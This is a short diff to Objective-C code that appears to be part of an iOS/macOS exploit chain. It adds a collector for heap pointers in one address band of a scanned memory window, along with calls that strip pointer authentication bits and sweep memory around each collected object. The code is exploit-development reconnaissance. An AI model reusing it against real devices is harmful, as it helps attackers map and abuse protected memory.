@@ -1365,6 +1365,19 @@ static void RouteBCollectNodeObjs(uint64_t v) {
     if (gRouteBNodeObjsN < 32)
         gRouteBNodeObjs[gRouteBNodeObjsN++] = v;
 }
+// beta157: the win+0x1528/0x1530/0x1538 objects (the 0xfe30a8/0xfe31ae
+// band in chain-0815/0830 -- the window array's TAIL objects, NEVER
+// swept; the win-band collector's 64-cap filled before the tail).
+static uint64_t gRouteBWinTail[16];
+static NSUInteger gRouteBWinTailN = 0;
+static void RouteBCollectWinTail(uint64_t v) {
+    if (!RouteBPointerPlausible(v)) return;
+    uint64_t band = (v >> 32) & 0xffff;
+    if (band < 0xfd00 || band > 0xfeff) return;
+    for (NSUInteger i = 0; i < gRouteBWinTailN; i += 1)
+        if (gRouteBWinTail[i] == v) return;
+    if (gRouteBWinTailN < 16) gRouteBWinTail[gRouteBWinTailN++] = v;
+}
 static void RouteBCollectRecVal7(uint64_t v) {
     if (!RouteBPointerPlausible(v)) return;
     uint64_t band = (v >> 32) & 0xffff;
@@ -2406,6 +2419,9 @@ typedef struct {
                 RouteBCollectRecVal8(word);
             // beta155: ALL plausible heap objects in the whole window.
             RouteBCollectWinAll(word);
+            // beta157: the win+0x1528/0x1530/0x1538 tail objects.
+            if (off >= 0x1528 && off <= 0x1538)
+                RouteBCollectWinTail(word);
             uint64_t t = RouteBStripPAC(word);
             if (!RouteBPointerPlausible(t)) continue;
             // Skip pointers landing back in the image (window neighbourhood).
@@ -3465,6 +3481,15 @@ typedef struct {
                 zweep("nodeobj", gRouteBNodeObjs[ni], 0x200);
             [self routeBCrumb:[NSString stringWithFormat:
                 @"ROUTE-B %@ NODESWEEP done", tag]];
+            // beta157: the win+0x1528/0x1530/0x1538 tail objects (the
+            // 0xfe30a8/0xfe31ae band). Sweep each +/-0x200.
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ WINTAILSWEEP start n=%lu", tag,
+                (unsigned long)gRouteBWinTailN]];
+            for (NSUInteger ti = 0; ti < gRouteBWinTailN; ti += 1)
+                zweep("wintail", gRouteBWinTail[ti], 0x200);
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ WINTAILSWEEP done", tag]];
             // beta145: the 0xfe2513 window band (the program-load heap per
             // the kext trace). Sweep the first 16 distinct objects, each
             // +/-0x100 (256 reads each = 4k total).
